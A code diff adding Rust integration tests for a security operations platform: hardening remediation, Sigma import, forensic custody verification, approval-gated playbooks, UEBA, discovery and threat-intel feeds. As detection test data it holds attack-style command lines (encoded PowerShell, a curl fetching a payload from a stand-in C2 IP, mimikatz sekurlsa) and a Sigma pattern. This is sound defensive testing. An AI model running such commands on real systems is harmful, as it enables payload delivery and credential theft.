@@ -13,6 +13,7 @@ use serde_json::{json, Value};
 use sqlx::postgres::PgPoolOptions;
 use std::sync::{Arc, Mutex};
 use std::time::{SystemTime, UNIX_EPOCH};
+use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tower::ServiceExt;
 use uuid::Uuid;
 
@@ -6293,4 +6294,813 @@ async fn secops_threat_intel_hunts_and_forensics_work() {
     // Agente sin token no puede ingresar.
     let res = send_with_headers(&app, "POST", "/api/agents/checkin", vec![], Some(json!({}))).await;
     assert_eq!(res.status(), StatusCode::UNAUTHORIZED);
+}
+
+#[tokio::test]
+async fn secops_advanced_forensics_custody_hardening_sigma_and_playbooks_work() {
+    let state = test_state().await;
+    let pool = state.pool.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/assets",
+            Some(json!({
+                "name": "Servidor avanzado",
+                "hostname": "adv-01",
+                "ip": "203.0.113.66",
+                "os": "linux",
+                "criticality": "alta"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let asset = json_body(res).await;
+    let asset_id = asset["id"].as_str().unwrap().to_string();
+    let agent_token = asset["agent_token"].as_str().unwrap().to_string();
+    let agent_headers = vec![("authorization", format!("Bearer {agent_token}"))];
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/agents/checkin",
+        agent_headers.clone(),
+        Some(json!({
+            "controls": [
+                {"control_type": "firewall", "name": "ufw", "status": "disabled", "detail": "inactivo"}
+            ],
+            "hardening": [
+                {"check_name": "firewall_enabled", "status": "failed", "severity": "alta",
+                 "detail": "ufw desactivado", "recommendation": "Activar firewall"}
+            ]
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/hardening/overview", None))
+        .await
+        .unwrap();
+    let hardening = json_body(res).await;
+    assert_eq!(hardening["failed"], 1);
+    let finding_id = hardening["findings"][0]["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/hardening/remediate",
+            Some(json!({"finding_id": finding_id})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let remediation = json_body(res).await;
+    let command_id = remediation["commands"][0]["id"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    assert_eq!(
+        remediation["commands"][0]["command_type"],
+        "enable_firewall"
+    );
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/agents/checkin",
+        agent_headers.clone(),
+        Some(json!({})),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+    let commands = json_body(res).await["commands"].as_array().unwrap().clone();
+    assert!(commands.iter().any(|command| command["id"] == command_id));
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        &format!("/api/agents/commands/{command_id}/ack"),
+        agent_headers.clone(),
+        Some(json!({
+            "status": "completed",
+            "result": {
+                "controls": [
+                    {"control_type": "firewall", "name": "ufw", "status": "enabled", "version": "0.36"}
+                ],
+                "hardening": [
+                    {"check_name": "firewall_enabled", "status": "passed", "severity": "alta",
+                     "detail": "ufw activo", "recommendation": ""}
+                ]
+            }
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/hardening/overview", None))
+        .await
+        .unwrap();
+    let hardening = json_body(res).await;
+    assert_eq!(hardening["failed"], 0);
+    assert_eq!(hardening["score_percent"], 100.0);
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/protection/overview", None))
+        .await
+        .unwrap();
+    let protection = json_body(res).await;
+    assert!(protection["controls"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|control| control["control_type"] == "firewall" && control["status"] == "enabled"));
+
+    let sigma_yaml = "title: PowerShell cifrado\nid: sigma-test-1\nlevel: high\nlogsource:\n  category: process_creation\ndetection:\n  selection:\n    CommandLine|contains: '-enc'\n  condition: selection\ntags:\n  - attack.t1059.001\n";
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/detection-rules/import-sigma",
+            Some(json!({"sigma_yaml": sigma_yaml})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let imported = json_body(res).await;
+    assert_eq!(imported["imported"], 1);
+    let rule = &imported["rules"][0];
+    assert_eq!(rule["field"], "command_line");
+    assert_eq!(rule["operator"], "contains");
+    assert_eq!(rule["severity"], "alta");
+    assert_eq!(rule["mitre"], "T1059.001");
+    assert_eq!(rule["event_type"], "process_start");
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/telemetry/events",
+            Some(json!({
+                "asset_id": asset_id,
+                "event_type": "process_start",
+                "process_name": "powershell.exe",
+                "command_line": "powershell.exe -enc SQBFAFgA",
+                "source_ip": "203.0.113.66",
+                "severity": "alta"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let detection = json_body(res).await;
+    let incident_id = detection["incident_ids"][0]
+        .as_str()
+        .expect("incidente de regla Sigma")
+        .to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/incidents",
+            Some(json!({
+                "title": "Caso cadena de custodia",
+                "severity": "media",
+                "summary": "Prueba de custodia y firma forense"
+            })),
+        ))
+        .await
+        .unwrap();
+    let custody_incident_id = json_body(res).await["id"].as_str().unwrap().to_string();
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/incidents/{custody_incident_id}/forensics"),
+            Some(json!({"asset_id": asset_id})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let collection = json_body(res).await;
+    let collection_id = collection["id"].as_str().unwrap().to_string();
+    let forensics_command = collection["command_id"].as_str().unwrap().to_string();
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/agents/checkin",
+        agent_headers.clone(),
+        Some(json!({})),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+    let commands = json_body(res).await["commands"].as_array().unwrap().clone();
+    assert!(commands
+        .iter()
+        .any(|command| command["id"] == forensics_command));
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        &format!("/api/agents/commands/{forensics_command}/ack"),
+        agent_headers.clone(),
+        Some(json!({
+            "status": "completed",
+            "result": {"artifacts": [
+                {"type": "process_list", "data": ["powershell.exe"]},
+                {"type": "network_connections", "data": ["198.51.100.10:443"]}
+            ]}
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            &format!("/api/forensics/{collection_id}"),
+            None,
+        ))
+        .await
+        .unwrap();
+    let forensics = json_body(res).await;
+    assert_eq!(forensics["status"], "completed");
+    assert!(forensics["artifacts_hash"].as_str().unwrap().len() == 64);
+    assert!(forensics["signature"]
+        .as_str()
+        .unwrap()
+        .starts_with("hmac-sha256="));
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            &format!("/api/forensics/{collection_id}/verify"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let verified = json_body(res).await;
+    assert_eq!(verified["intact"], true);
+    assert_eq!(verified["hash_matches"], true);
+    assert_eq!(verified["signature_valid"], true);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/forensics/{collection_id}/custody"),
+            Some(json!({"action": "exported", "details": {"dest": "perito"}})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            &format!("/api/forensics/{collection_id}/custody"),
+            None,
+        ))
+        .await
+        .unwrap();
+    let custody = json_body(res).await;
+    let actions: Vec<String> = custody["events"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|event| event["action"].as_str().map(str::to_string))
+        .collect();
+    for expected in ["requested", "collected", "verified", "exported"] {
+        assert!(
+            actions.iter().any(|action| action == expected),
+            "falta {expected}"
+        );
+    }
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            &format!("/api/forensics/{collection_id}/manifest"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let manifest = json_body(res).await;
+    assert_eq!(
+        manifest["collection"]["artifacts_hash"],
+        forensics["artifacts_hash"]
+    );
+    assert!(manifest["exported_at"].is_string());
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/forensics", None))
+        .await
+        .unwrap();
+    let listed = json_body(res).await;
+    assert!(listed
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|item| item["id"] == collection_id && item["status"] == "completed"));
+
+    // Seguridad multiempresa: otra empresa no puede ver ni listar la evidencia.
+    let res = app
+        .clone()
+        .oneshot(global_viewer(
+            "GET",
+            &format!("/api/forensics/{collection_id}"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::NOT_FOUND);
+    let res = app
+        .clone()
+        .oneshot(global_viewer("GET", "/api/forensics", None))
+        .await
+        .unwrap();
+    assert_eq!(json_body(res).await.as_array().unwrap().len(), 0);
+
+    // Manipulación de artefactos: la verificación debe detectar el cambio.
+    sqlx::query(
+        "UPDATE forensic_collections
+         SET artifacts = '{\"tampered\": true}'::jsonb
+         WHERE id = $1",
+    )
+    .bind(&collection_id)
+    .execute(&pool)
+    .await
+    .unwrap();
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "GET",
+            &format!("/api/forensics/{collection_id}/verify"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let tampered = json_body(res).await;
+    assert_eq!(tampered["intact"], false);
+    assert_eq!(tampered["hash_matches"], false);
+    let _ = incident_id;
+}
+
+#[tokio::test]
+async fn secops_advanced_playbooks_ueba_discovery_metrics_hunts_and_feeds_work() {
+    let state = test_state().await;
+    let pool = state.pool.clone();
+    let app = app(state);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/assets",
+            Some(json!({
+                "name": "Activo playbook",
+                "hostname": "pb-01",
+                "ip": "203.0.113.200",
+                "os": "linux",
+                "criticality": "critica"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let asset = json_body(res).await;
+    let asset_id = asset["id"].as_str().unwrap().to_string();
+    let agent_token = asset["agent_token"].as_str().unwrap().to_string();
+    let agent_headers = vec![("authorization", format!("Bearer {agent_token}"))];
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            "/api/playbooks",
+            Some(json!({
+                "name": "Contención automática",
+                "trigger_event": "ataque_confirmado",
+                "conditions": {"severity": ["alta", "critica"]},
+                "steps": [
+                    {"action": "tag_incident", "args": {"tags": ["playbook-auto"]}},
+                    {"action": "isolate_asset", "args": {"asset_id": asset_id}}
+                ]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let playbook_id = json_body(res).await["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/threat-intel/indicators",
+            Some(json!({
+                "indicator_type": "ip",
+                "value": "198.51.100.77",
+                "threat_type": "c2",
+                "confidence": 95,
+                "source": "test"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/telemetry/events",
+            Some(json!({
+                "asset_id": asset_id,
+                "event_type": "network_connection",
+                "process_name": "curl",
+                "command_line": "curl https://198.51.100.77/payload",
+                "source_ip": "198.51.100.77",
+                "dest_ip": "203.0.113.200",
+                "severity": "alta"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let incident_id = json_body(res).await["incident_ids"][0]
+        .as_str()
+        .unwrap()
+        .to_string();
+
+    let tags: Vec<String> = sqlx::query_scalar("SELECT tags FROM incidents WHERE id = $1")
+        .bind(&incident_id)
+        .fetch_one(&pool)
+        .await
+        .unwrap();
+    assert!(tags.contains(&"playbook-auto".to_string()));
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "GET",
+            &format!("/api/playbooks/runs?incident_id={incident_id}"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let runs = json_body(res).await;
+    let run = &runs[0];
+    assert_eq!(run["playbook_id"], playbook_id);
+    assert_eq!(run["status"], "awaiting_approval");
+    assert_eq!(run["results"][0]["action"], "tag_incident");
+    assert_eq!(run["results"][0]["status"], "completed");
+    assert_eq!(run["results"][1]["action"], "isolate_asset");
+    assert_eq!(run["results"][1]["status"], "pending_approval");
+    let run_id = run["id"].as_str().unwrap().to_string();
+
+    // Un lector no puede aprobar acciones destructivas.
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/approve"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::FORBIDDEN);
+
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/playbooks/runs/{run_id}/approve"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let approved = json_body(res).await;
+    assert_eq!(approved["status"], "completed");
+    assert_eq!(approved["results"][1]["status"], "completed");
+    let isolated: bool = sqlx::query_scalar("SELECT isolated FROM assets WHERE id = $1")
+        .bind(&asset_id)
+        .fetch_one(&pool)
+        .await
+        .unwrap();
+    assert!(isolated);
+
+    for _ in 0..6 {
+        let res = app
+            .clone()
+            .oneshot(acme(
+                "POST",
+                "/api/telemetry/events",
+                Some(json!({
+                    "asset_id": asset_id,
+                    "event_type": "process_start",
+                    "process_name": "mimikatz.exe",
+                    "command_line": "mimikatz sekurlsa",
+                    "user_name": "root",
+                    "source_ip": "203.0.113.201",
+                    "severity": "alta"
+                })),
+            ))
+            .await
+            .unwrap();
+        assert_eq!(res.status(), StatusCode::OK);
+    }
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/ueba/anomalies", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let ueba = json_body(res).await;
+    assert!(ueba["count"].as_u64().unwrap() >= 1);
+    let kinds: Vec<String> = ueba["anomalies"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|anomaly| anomaly["kind"].as_str().map(str::to_string))
+        .collect();
+    assert!(kinds.iter().any(|kind| kind == "user_spike"));
+    assert!(kinds.iter().any(|kind| kind == "new_high_severity_process"));
+
+    let res = app
+        .clone()
+        .oneshot(acme("POST", "/api/ueba/analyze", None))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let ueba_analysis = json_body(res).await;
+    assert!(!ueba_analysis["incident_ids"].as_array().unwrap().is_empty());
+    let ueba_incidents: i64 = sqlx::query_scalar(
+        "SELECT COUNT(*) FROM incidents WHERE company_id = 'ACME-001' AND tags @> ARRAY['ueba']::text[]",
+    )
+    .fetch_one(&pool)
+    .await
+    .unwrap();
+    assert!(ueba_incidents >= 1);
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/discovery/assets",
+            Some(json!({"ip": "203.0.113.150", "hostname": "snmp-switch", "source": "snmp"})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let discovered_id = json_body(res).await["id"].as_str().unwrap().to_string();
+    let res = app
+        .clone()
+        .oneshot(acme_admin(
+            "POST",
+            &format!("/api/discovery/assets/{discovered_id}/promote"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let promoted = json_body(res).await;
+    assert!(promoted["agent_token"]
+        .as_str()
+        .unwrap()
+        .starts_with("agt_"));
+
+    let res = send_with_headers(
+        &app,
+        "POST",
+        "/api/agents/checkin",
+        agent_headers.clone(),
+        Some(json!({
+            "discovered_assets": [{"ip": "203.0.113.151", "hostname": "peer-01"}],
+            "metric_samples": [
+                {"source": "snmp", "metric_name": "ifInOctets", "value": 1234.5,
+                 "labels": {"if": "eth0"}}
+            ]
+        })),
+    )
+    .await;
+    assert_eq!(res.status(), StatusCode::OK);
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/discovery/assets", None))
+        .await
+        .unwrap();
+    let discovered = json_body(res).await;
+    assert!(discovered
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|asset| asset["ip"] == "203.0.113.151" && asset["hostname"] == "peer-01"));
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/metrics/samples",
+            Some(json!({
+                "source": "netflow",
+                "samples": [
+                    {"metric_name": "bytes_out", "value": 500.0,
+                     "labels": {"dst": "203.0.113.9"}}
+                ]
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    assert_eq!(json_body(res).await["inserted"], 1);
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/metrics/samples?source=snmp", None))
+        .await
+        .unwrap();
+    let snmp = json_body(res).await;
+    assert!(snmp
+        .as_array()
+        .unwrap()
+        .iter()
+        .any(|sample| sample["metric_name"] == "ifInOctets"));
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            "/api/hunts/saved",
+            Some(json!({
+                "name": "Mimikatz check",
+                "hypothesis": "Credential dumping",
+                "query": {"process_name": "mimikatz"},
+                "schedule_frequency": "daily"
+            })),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::CREATED);
+    let hunt = json_body(res).await;
+    assert_eq!(hunt["schedule_frequency"], "daily");
+    let hunt_id = hunt["id"].as_str().unwrap().to_string();
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "PATCH",
+            &format!("/api/hunts/saved/{hunt_id}"),
+            Some(json!({"schedule_frequency": "weekly", "enabled": true})),
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    assert_eq!(json_body(res).await["schedule_frequency"], "weekly");
+
+    let res = app
+        .clone()
+        .oneshot(acme(
+            "POST",
+            &format!("/api/hunts/saved/{hunt_id}/run"),
+            None,
+        ))
+        .await
+        .unwrap();
+    assert_eq!(res.status(), StatusCode::OK);
+    let hunt_run = json_body(res).await;
+    assert!(hunt_run["count"].as_u64().unwrap() >= 1);
+    assert!(hunt_run["incident_id"].is_string());
+    let hunt_incidents: i64 = sqlx::query_scalar(
+        "SELECT COUNT(*) FROM incidents WHERE company_id = 'ACME-001' AND title LIKE '[HUNT]%'",
+    )
+    .fetch_one(&pool)
+    .await
+    .unwrap();
+    assert!(hunt_incidents >= 1);
+
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let addr = listener.local_addr().unwrap();
+    let server = tokio::spawn(async move {
+        for _ in 0..3 {
+            let Ok((mut socket, _)) = listener.accept().await else {
+                break;
+            };
+            let mut buffer = [0u8; 4096];
+            let read = AsyncReadExt::read(&mut socket, &mut buffer)
+                .await
+                .unwrap_or(0);
+            let request = String::from_utf8_lossy(&buffer[..read]);
+            let (content_type, body) = if request.contains("/misp") {
+                (
+                    "application/json",
+                    r#"{"response":[{"Attribute":[{"type":"domain","value":"malicious.example","category":"Network activity"},{"type":"sha256","value":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa","category":"Payload"}]}]}"#,
+                )
+            } else if request.contains("/csv") {
+                (
+                    "text/csv",
+                    "indicator_type,value,threat_type,confidence\nip,198.51.100.101,scanner,80\n",
+                )
+            } else {
+                (
+                    "application/json",
+                    r#"{"type":"bundle","objects":[{"type":"indicator","pattern":"[ipv4-addr:value = '198.51.100.99']","labels":["c2"],"confidence":90,"valid_until":"2030-01-01T00:00:00Z"}]}"#,
+                )
+            };
+            let response = format!(
+                "HTTP/1.1 200 OK\r\nContent-Type: {content_type}\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                body.len()
+            );
+            let _ = AsyncWriteExt::write_all(&mut socket, response.as_bytes()).await;
+            let _ = AsyncWriteExt::shutdown(&mut socket).await;
+        }
+    });
+
+    for (name, feed_type, path) in [
+        ("STIX test", "stix", "stix"),
+        ("MISP test", "misp", "misp"),
+        ("CSV test", "csv", "csv"),
+    ] {
+        let res = app
+            .clone()
+            .oneshot(acme(
+                "POST",
+                "/api/threat-intel/feeds",
+                Some(json!({
+                    "name": name,
+                    "feed_type": feed_type,
+                    "url": format!("http://{addr}/{path}")
+                })),
+            ))
+            .await
+            .unwrap();
+        assert_eq!(res.status(), StatusCode::CREATED);
+        let feed_id = json_body(res).await["id"].as_str().unwrap().to_string();
+        let res = app
+            .clone()
+            .oneshot(acme(
+                "POST",
+                &format!("/api/threat-intel/feeds/{feed_id}/run"),
+                None,
+            ))
+            .await
+            .unwrap();
+        assert_eq!(res.status(), StatusCode::OK);
+        let result = json_body(res).await;
+        assert!(
+            result["imported"].as_u64().unwrap() >= 1,
+            "feed {feed_type}"
+        );
+    }
+    server.abort();
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/threat-intel/indicators", None))
+        .await
+        .unwrap();
+    let indicators = json_body(res).await;
+    let values: Vec<String> = indicators
+        .as_array()
+        .unwrap()
+        .iter()
+        .filter_map(|indicator| indicator["value"].as_str().map(str::to_string))
+        .collect();
+    assert!(values.contains(&"198.51.100.99".to_string()));
+    assert!(values.contains(&"malicious.example".to_string()));
+    assert!(values.contains(&"198.51.100.101".to_string()));
+
+    let res = app
+        .clone()
+        .oneshot(acme("GET", "/api/threat-intel/feeds", None))
+        .await
+        .unwrap();
+    let feeds = json_body(res).await;
+    assert_eq!(feeds.as_array().unwrap().len(), 3);
+    assert!(feeds
+        .as_array()
+        .unwrap()
+        .iter()
+        .all(|feed| feed["last_status"] == "ok"));
 }
